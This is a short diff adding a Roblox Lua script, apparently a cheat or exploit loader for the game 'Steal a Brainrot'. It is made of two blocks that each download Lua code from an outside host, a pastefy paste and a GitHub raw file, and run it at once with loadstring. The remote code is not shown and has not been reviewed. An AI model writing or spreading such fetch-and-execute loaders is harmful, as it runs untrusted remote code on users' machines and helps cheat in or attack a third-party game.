@@ -1,0 +1,7 @@
+task.spawn(function()
+    loadstring(game:HttpGet("https://pastefy.app/0bbCnIyG/raw"))()
+end)
+
+task.spawn(function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/platinww/CrustyMain/refs/heads/main/Steal-A-Brainrot/OGBlock.lua"))()
+end)
